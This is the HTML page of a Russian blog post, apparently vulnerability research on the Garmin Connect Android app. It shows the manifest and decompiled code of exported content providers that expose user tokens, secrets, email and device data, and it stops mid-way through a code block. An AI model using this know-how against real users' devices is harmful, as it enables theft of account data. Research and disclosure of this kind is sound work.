@@ -1,0 +1,1005 @@
+
+
+<!DOCTYPE html>
+<html lang="ru" itemscope itemtype="http://schema.org/WebPage">
+  <head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><script>
+      (function() {
+        var saved = localStorage.getItem('theme');
+        var dark = false;
+        if (saved === 'dark') {
+          document.documentElement.setAttribute('data-theme', 'dark');
+          dark = true;
+        } else if (saved === 'light') {
+          document.documentElement.setAttribute('data-theme', 'light');
+        } else if (window.matchMedia('(prefers-color-scheme: dark)').matches) {
+          document.documentElement.setAttribute('data-theme', 'dark');
+          dark = true;
+        }
+        var hljsDark = document.getElementById('hljs-dark');
+        if (hljsDark) {
+          hljsDark.disabled = !dark;
+        }
+      })();
+    </script>
+
+  <meta charset="utf-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+
+ 
+
+
+  <title>Инъекция для атлета</title>
+
+  <meta name="description" content="После очередной тренировки на которой у меня опять не работал GPS, я решил попробовать покопать прошивку моих спортивных часов чтобы попытаться понять в чем может быть проблема. Прошивки в свободном доступе я не нашел, поэтому решил зайти со стороны android приложения и проверить можно ли получить прошивку через него. Так и началась эта история&hellip;
+
+  
+
+
+  
+    
+      
+    
+    
+  
+">
+  <meta name="author" content="Fi5t"/><script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "http://localhost:1313/#website",
+  "@type": "WebSite",
+  "name": "(не)Уникальный опыт",
+  "url": "http://localhost:1313/"
+}
+</script>
+<script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@id": "http://localhost:1313/#organization",
+  "@type": "Organization",
+  "name": "Fi5t",
+  "url": "http://localhost:1313/"
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "http://localhost:1313/ru/posts/injection-for-an-athlete/",
+  "@type": "WebPage",
+  "breadcrumb": {
+    "@id": "http://localhost:1313/ru/posts/injection-for-an-athlete/#breadcrumb"
+  },
+  "name": "Инъекция для атлета",
+  "url": "http://localhost:1313/ru/posts/injection-for-an-athlete/"
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "http://localhost:1313/ru/posts/injection-for-an-athlete/#breadcrumb",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    {
+      "@type": "ListItem",
+      "item": "http://localhost:1313/",
+      "name": "Home",
+      "position": 1
+    },
+    {
+      "@type": "ListItem",
+      "item": "http://localhost:1313/ru/posts/",
+      "name": "Posts",
+      "position": 2
+    },
+    {
+      "@type": "ListItem",
+      "item": "http://localhost:1313/ru/posts/injection-for-an-athlete/",
+      "name": "Инъекция для атлета",
+      "position": 3
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@id": "http://localhost:1313/ru/posts/injection-for-an-athlete/#article",
+  "@type": "Article",
+  "author": {
+    "@id": "http://localhost:1313/#author",
+    "@type": "Person",
+    "name": "Fi5t",
+    "url": "http://localhost:1313/"
+  },
+  "dateCreated": "2025-11-14T00:00:00+00:00",
+  "dateModified": "2025-11-14T00:00:00+00:00",
+  "datePublished": "2025-11-14T00:00:00+00:00",
+  "description": "После очередной тренировки на которой у меня опять не работал GPS, я решил попробовать покопать прошивку моих спортивных часов чтобы попытаться понять в чем может быть проблема. Прошивки в свободном доступе я не нашел, поэтому решил зайти со стороны android приложения и проверить можно ли получить прошивку через него. Так и началась эта история…\n",
+  "headline": "Инъекция для атлета",
+  "image": "http://localhost:1313/img/avatar-icon.jpg",
+  "inLanguage": "ru",
+  "isPartOf": {
+    "@id": "http://localhost:1313/ru/posts/injection-for-an-athlete/"
+  },
+  "keywords": [],
+  "mainEntityOfPage": {
+    "@id": "http://localhost:1313/ru/posts/injection-for-an-athlete/"
+  },
+  "publisher": {
+    "@type": "Organization",
+    "logo": {
+      "@type": "ImageObject",
+      "height": 60,
+      "url": "http://localhost:1313/img/avatar-icon.jpg",
+      "width": 60
+    },
+    "name": "(не)Уникальный опыт"
+  },
+  "timeRequired": "PT10M",
+  "wordCount": 2012
+}
+</script>
+
+
+<meta property="og:url" content="http://localhost:1313/ru/posts/injection-for-an-athlete/">
+	<meta property="og:site_name" content="(не)Уникальный опыт">
+	<meta property="og:title" content="Инъекция для атлета">
+	<meta property="og:description" content="После очередной тренировки на которой у меня опять не работал GPS, я решил попробовать покопать прошивку моих спортивных часов чтобы попытаться понять в чем может быть проблема. Прошивки в свободном доступе я не нашел, поэтому решил зайти со стороны android приложения и проверить можно ли получить прошивку через него. Так и началась эта история…">
+	<meta property="og:locale" content="ru_ru">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2025-11-14T00:00:00+00:00">
+		<meta property="article:modified_time" content="2025-11-14T00:00:00+00:00">
+
+<link rel="canonical" href="http://localhost:1313/ru/posts/injection-for-an-athlete/" />
+  <meta name="twitter:title" content="Инъекция для атлета" />
+  <meta name="twitter:description" content="После очередной тренировки на которой у меня опять не работал GPS, я решил попробовать покопать прошивку моих спортивных часов чтобы попытаться понять в чем может быть проблема. Прошивки в свободном …">
+  <meta name="twitter:image" content="http://localhost:1313/img/avatar-icon.jpg" />
+  <meta name="twitter:card" content="summary_large_image" />
+
+  <link href='/img/favicon.ico' rel='icon' type='image/x-icon'/>
+<meta name="generator" content="Hugo 0.162.1">
+<link rel="alternate" href="http://localhost:1313/ru/index.xml" type="application/rss+xml" title="(не)Уникальный опыт">
+
+
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.45/dist/katex.min.css" integrity="sha384-UA8juhPf75SzzAMA/4fo3yOU7sBJ0om7SCD2GHq0fZqZco6tr1UCV7nUbk9J90JM" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/brands.css" integrity="sha384-+PvcAGLOWIanfjuRoscHUyZB100N7wP779T8D3ao0FniyFFKMw9MIJpgtJO3+pdF" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/fontawesome.css" integrity="sha384-mj4mLShEAyWi4Bui9LmFkAjPYWof6WrG8DfS8ebHhjm4/MClMqMMHpQzehNk5HeM" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/regular.css" integrity="sha384-eS8Ja07iO8AOH11Hzegc5aZyN8CpY+oFwClH6MIlOKUOA3J4Oqjt8Xia9VUSU0GB" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/solid.css" integrity="sha384-LpGibDKKReBRP3epUOaN9WBgkrQ1pJIvrrTugkYxVQgDvYuMCRaXk6YkrZ/h3aWk" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/svg.css" integrity="sha384-V18zH+yIEosaHAByV0h4dqHHMPzBxZ7CYz9GQ1YsLTE9QIkEme0jAw9Qir7aIFT+" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/svg-with-js.css" integrity="sha384-K25UPiwKhSAcEPQskU+UjXpz4iScCTNX5tcEpAGp1hQFNkOoIIwZiV69SfEfaRjK" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/v4-font-face.css" integrity="sha384-YFnAdl87B7pW+Vhp7w9pvA8ZdBL8DQni4/++wrZ0f7o/Sc0pyThczmxZk9xLyc0Z" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/v4-shims.css" integrity="sha384-FnTDI00psVcN3KkfAip/6yRCeN17N3R7HZoAj+2+nttp8n1/vHfYUWvlscoUUhGJ" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v7.2.0/css/v5-font-face.css" integrity="sha384-FUMXkSpZU/e6Ua2owr0Mktp/gtxxiK1OgCS1vDr8Lsz+gbyDFMSiKeHBRa07EjDn" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.8/dist/css/bootstrap.min.css" integrity="sha384-sRIl4kxILFvY47J16cr9ZwB07vP4J8+LH7qKQnuqkuIAvNWLzeN8tE5YBujZqJLB" crossorigin="anonymous">
+
+  <link rel="stylesheet" href="/css/main.css" />
+  <link rel="stylesheet" href="/css/print.css" media="print" /><link rel="stylesheet" href="/css/dark.css" /><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Lora:ital,wght@0,400;0,700;1,400;1,700&display=swap" />
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Open+Sans:ital,wght@0,400;0,600;0,700;1,400;1,600;1,700&display=swap" /><link rel="stylesheet" href="/css/syntax.css" /><link id="hljs-dark" rel="stylesheet" href="/css/syntax-dark.css" /><link rel="stylesheet" href="/css/codeblock.css" /><link rel="stylesheet" href="/css/toc.css" /><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+
+  </head>
+  <body>
+    <nav class="navbar navbar-expand-md navbar-light navbar-custom fixed-top">
+  <div class="container-fluid">
+    <a class="navbar-brand" href="http://localhost:1313/ru/">(не)Уникальный опыт</a>
+    <div class="d-flex align-items-center">
+      
+      
+      
+      
+      
+      
+      <button class="theme-toggle" id="toc-toggle" aria-label="Table of contents" data-bs-toggle="tooltip" data-bs-placement="bottom" title="Table of contents">
+        <span class="fas fa-list"></span>
+      </button>
+      
+      
+      
+      <button class="theme-toggle" id="theme-toggle" aria-label="Тема" data-bs-toggle="tooltip" data-bs-placement="bottom" data-tooltip-auto="Авто (по системе)" data-tooltip-light="Светлый режим" data-tooltip-dark="Тёмный режим" title="Авто (по системе)">
+        <span class="fas fa-adjust" id="theme-icon-auto"></span>
+        <span class="fas fa-sun" id="theme-icon-light" style="display: none;"></span>
+        <span class="fas fa-moon" id="theme-icon-dark" style="display: none;"></span>
+      </button>
+      
+      
+      <button type="button" class="navbar-toggler" data-bs-toggle="collapse" data-bs-target="#main-navbar" aria-controls="main-navbar" aria-expanded="false" aria-label="Навигация">
+        <span class="navbar-toggler-icon"></span>
+      </button>
+    </div>
+
+    <div class="collapse navbar-collapse" id="main-navbar">
+      <ul class="navbar-nav ms-auto">
+        
+          
+          
+          
+            <li class="nav-item" >
+              <a class="nav-link" title="Tags" href="/ru/tags">Tags</a>
+            </li>
+          
+        
+
+          
+            
+            
+            
+            
+              
+                <li class="nav-item" >
+                  <a class="nav-link" href="http://localhost:1313/en/posts/injection-for-an-athlete/">en</a>
+                </li>
+              
+            
+          
+        
+
+        
+      </ul>
+      
+
+    </div>
+
+    
+    
+      
+        <div class="avatar-container">
+          <div class="avatar-img-border">
+            <a title="(не)Уникальный опыт" href="http://localhost:1313/ru/">
+              <img class="avatar-img" src="/img/avatar-icon.jpg" alt="(не)Уникальный опыт" />
+             
+            </a>
+          </div>
+        </div>
+      
+    
+
+  </div>
+</nav>
+
+
+
+
+
+
+
+
+    
+
+
+
+
+  
+
+  <header class="header-section ">
+    
+    
+    <div class="intro-header no-img">
+      <div class="container">
+        <div class="row">
+          <div class="col-md-10 offset-md-1">
+            <div class="posts-heading">
+              
+              
+                <h1>Инъекция для атлета</h1>
+              
+              
+              
+              
+
+
+              
+                <span class="post-meta">
+  
+  
+  
+  
+  <i class="fas fa-calendar"></i>&nbsp;Опубликовано ноября 14, 2025
+  
+  
+    &nbsp;|&nbsp;<i class="fas fa-clock"></i>&nbsp;10&nbsp;минут
+  
+  
+    &nbsp;|&nbsp;<i class="fas fa-book"></i>&nbsp;2012&nbsp;слова
+  
+  &nbsp;|&nbsp;<i class="fas fa-user"></i>&nbsp;Fi5t
+  &nbsp;&bull;&nbsp;Другие языки: <a href="http://localhost:1313/en/posts/injection-for-an-athlete/" lang="en">en</a>
+</span>
+
+              
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  
+    
+
+  </header>
+
+
+    
+  <div class="container" role="main">
+    <div class="row">
+      <div class="col-md-10 offset-md-1">
+        <article role="main" class="blog-post">
+          
+
+          
+
+          <p>После очередной тренировки на которой у меня опять не работал GPS, я решил попробовать покопать прошивку моих спортивных часов чтобы попытаться понять в чем может быть проблема. Прошивки в свободном доступе я не нашел, поэтому решил зайти со стороны android приложения и проверить можно ли получить прошивку через него. Так и началась эта история&hellip;</p>
+
+  
+<link rel="stylesheet" href="/css/hugo-easy-gallery.css" />
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/kdpv.png" alt="/img/injection-for-an-athlete/kdpv.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/kdpv.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+
+<p>Для начала я решил проанализировать манифест приложения. Вдруг там что-то интересное попадется по пути. Интересное нашлось довольно быстро:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-xml" data-lang="xml"><span class="line"><span class="cl"><span class="nt">&lt;provider</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:name=</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.DevicesProvider&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:protectionLevel=</span><span class="s">&#34;signature&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:enabled=</span><span class="s">&#34;true&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:exported=</span><span class="s">&#34;true&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:authorities=</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.devices&#34;</span><span class="nt">/&gt;</span>
+</span></span><span class="line"><span class="cl"><span class="nt">&lt;provider</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:name=</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.SSOProvider&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:protectionLevel=</span><span class="s">&#34;signature&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:enabled=</span><span class="s">&#34;true&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:exported=</span><span class="s">&#34;true&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="na">android:authorities=</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.sso&#34;</span><span class="nt">/&gt;</span>
+</span></span></code></pre></div><p>Пара экспортированных content provider-ов с довольно интригующим флагом <code>android:protectionLevel=&quot;signature&quot;</code>. Почему интригующим? Да потому что согласно <a href="https://developer.android.com/guide/topics/manifest/provider-element">официальной документации</a> у провайдеров <strong>нет</strong> такого флага. А это означало, что разработчик исходил из совершенно неверных предпосылок о безопасности этих компонентов и фактически сделал доступными для всех, вместо того чтобы открыть доступ только для приложений из экосистемы.</p>
+<h2 id="ssoprovider">SSOProvider</h2>
+<p>Первым делом я проанализировал <code>SSOProvider</code>, и данные которые он предоставлял выглядели выглядели довольно интересно:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-java" data-lang="java"><span class="line"><span class="cl"><span class="kd">public</span><span class="w"> </span><span class="kd">class</span> <span class="nc">SSOProvider</span><span class="w"> </span><span class="kd">extends</span><span class="w"> </span><span class="n">ContentProvider</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="kd">public</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="n">Bundle</span><span class="w"> </span><span class="nf">m8137a</span><span class="p">()</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">		</span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">Bundle</span><span class="w"> </span><span class="n">bundle</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">Bundle</span><span class="p">(</span><span class="n">5</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">bundle</span><span class="p">.</span><span class="na">putString</span><span class="p">(</span><span class="s">&#34;serverEnvironment&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">GCMSettingManager</span><span class="p">.</span><span class="na">m9390s</span><span class="p">().</span><span class="na">f125010a</span><span class="p">.</span><span class="na">name</span><span class="p">());</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">bundle</span><span class="p">.</span><span class="na">putLong</span><span class="p">(</span><span class="s">&#34;userProfileID&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">userProfilePk</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">bundle</span><span class="p">.</span><span class="na">putString</span><span class="p">(</span><span class="s">&#34;connectUserToken&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">mo29850g</span><span class="p">.</span><span class="na">f250a</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">bundle</span><span class="p">.</span><span class="na">putString</span><span class="p">(</span><span class="s">&#34;connectUserSecret&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">str</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">bundle</span><span class="p">.</span><span class="na">putString</span><span class="p">(</span><span class="s">&#34;userName&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">GCMSettingManager</span><span class="p">.</span><span class="na">m9349D</span><span class="p">());</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="n">bundle</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nd">@Override</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	</span><span class="kd">public</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Bundle</span><span class="w"> </span><span class="nf">call</span><span class="p">(</span><span class="n">String</span><span class="w"> </span><span class="n">str</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">str2</span><span class="p">,</span><span class="w"> </span><span class="n">Bundle</span><span class="w"> </span><span class="n">bundle</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">TextUtils</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">(</span><span class="n">str</span><span class="p">))</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="k">return</span><span class="w"> </span><span class="kc">null</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="s">&#34;getSignedInUserInfo&#34;</span><span class="p">.</span><span class="na">equals</span><span class="p">(</span><span class="n">str</span><span class="p">))</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="n">h2</span><span class="p">.</span><span class="na">m8516g</span><span class="p">(</span><span class="s">&#34;SSOProvider&#34;</span><span class="p">,</span><span class="w"> </span><span class="s">&#34;Fix me developer, I am not handling methodToCall &#34;</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">str</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="k">return</span><span class="w"> </span><span class="kc">null</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="k">try</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="k">return</span><span class="w"> </span><span class="n">m8137a</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="p">}</span><span class="w"> </span><span class="k">catch</span><span class="w"> </span><span class="p">(</span><span class="n">ExceptionInInitializerError</span><span class="w"> </span><span class="n">e12</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="n">h2</span><span class="p">.</span><span class="na">C5191a</span><span class="p">.</span><span class="na">m8520d</span><span class="p">(</span><span class="s">&#34;SSOProvider&#34;</span><span class="p">,</span><span class="w"> </span><span class="s">&#34;Exception in SSOProvider calling getSignedInUserInfo(): &#34;</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">e12</span><span class="p">.</span><span class="na">getMessage</span><span class="p">());</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	        </span><span class="k">return</span><span class="w"> </span><span class="kc">null</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	</span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
+</span></span></span></code></pre></div><p>Из декомпилированного кода провайдера видно, что для получения пользовательских данных нужно вызвать метод <code>getSignedInUserInfo</code>. Здесь нет никаких дополнительных ограничений, а значит любое приложение может эту информацию получить. Я воспользовался <code>adb</code> чтобы посмотреть присутствуют ли заявленные данные в этом провайдере или он является устаревшим и пустым. Предварительно залогинившись в самом приложении, я вызвал метод <code>getSignedInUserInfo</code></p>
+
+  
+
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/ssoprovider.png" alt="/img/injection-for-an-athlete/ssoprovider.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/ssoprovider.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+
+<p>Выглядит весьма полезно, и это мог бы быть шикарнейший захват аккаунта, но нет. Извлеченных для получения авторизационного токена пользователя недостаточно. Помимо пары <code>userToken/userSecret</code> нужна еще одна: <code>consumerToken/consumerSecret</code>. А их можно получить только зарегистрировавшись в программе разработчиков Garmin. Но проверить эту гипотезу я не смог, т.к. регистрация в этой программе требует обязательной верификации со стороны Garmin. Поэтому максимум, что можно извлечь из этой уязвимости это получение email авторизованного пользователя и его идентификатор профиля.</p>
+<h2 id="devicesprovider">DevicesProvider</h2>
+<p>С этим провайдером оказалось все гораздо интереснее. Он позволяет получить информацию о подключенных устройствах пользователя. Также есть возможность указать конкретный идентификатор устройства чтобы получить данные только по нему:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-java" data-lang="java"><span class="line"><span class="cl"><span class="kd">public</span><span class="w"> </span><span class="kd">class</span> <span class="nc">DevicesProvider</span><span class="w"> </span><span class="kd">extends</span><span class="w"> </span><span class="n">ContentProvider</span><span class="w"> </span><span class="kd">implements</span><span class="w"> </span><span class="n">BaseColumns</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="kd">public</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">UriMatcher</span><span class="w"> </span><span class="n">f23097a</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="kd">static</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">UriMatcher</span><span class="w"> </span><span class="n">uriMatcher</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">UriMatcher</span><span class="p">(</span><span class="o">-</span><span class="n">1</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">f23097a</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">uriMatcher</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">uriMatcher</span><span class="p">.</span><span class="na">addURI</span><span class="p">(</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.devices&#34;</span><span class="p">,</span><span class="w"> </span><span class="s">&#34;devices/product_nbrs/*&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">1</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">uriMatcher</span><span class="p">.</span><span class="na">addURI</span><span class="p">(</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.devices&#34;</span><span class="p">,</span><span class="w"> </span><span class="s">&#34;devices&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">2</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">uriMatcher</span><span class="p">.</span><span class="na">addURI</span><span class="p">(</span><span class="s">&#34;com.garmin.android.apps.connectmobile.contentprovider.devices.sdk&#34;</span><span class="p">,</span><span class="w"> </span><span class="s">&#34;devices/product_nbrs/*&#34;</span><span class="p">,</span><span class="w"> </span><span class="n">3</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="kd">public</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="n">C37963a</span><span class="w"> </span><span class="nf">m10126a</span><span class="p">(</span><span class="n">ArrayList</span><span class="w"> </span><span class="n">arrayList</span><span class="p">,</span><span class="w"> </span><span class="kt">boolean</span><span class="w"> </span><span class="n">z7</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">arrayList2</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">C37964b</span><span class="p">(</span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">mo7425r2</span><span class="p">(),</span><span class="w"> </span><span class="n">strMo7391L</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">getPartNumber</span><span class="p">(),</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">getProductNumber</span><span class="p">(),</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">getSoftwareVersion</span><span class="p">(),</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">C3008b</span><span class="p">.</span><span class="na">m6553g</span><span class="p">(</span><span class="n">interfaceC3736e</span><span class="p">),</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">getDisplayName</span><span class="p">(),</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">mo7410d</span><span class="p">(),</span><span class="w"> </span><span class="n">c3735d</span><span class="p">.</span><span class="na">f15835c</span><span class="p">,</span><span class="w"> </span><span class="n">i12</span><span class="p">,</span><span class="w"> </span><span class="n">z7</span><span class="w"> </span><span class="o">?</span><span class="w"> </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">mo7412d3</span><span class="p">()</span><span class="w"> </span><span class="p">:</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="n">z7</span><span class="w"> </span><span class="o">?</span><span class="w"> </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">mo7382E2</span><span class="p">()</span><span class="w"> </span><span class="p">:</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="n">z7</span><span class="w"> </span><span class="o">?</span><span class="w"> </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">mo7426s</span><span class="p">()</span><span class="w"> </span><span class="p">:</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="n">interfaceC3736e</span><span class="p">.</span><span class="na">mo7409c</span><span class="p">()));</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">C37963a</span><span class="p">(</span><span class="n">arrayList2</span><span class="p">);</span><span class="w">
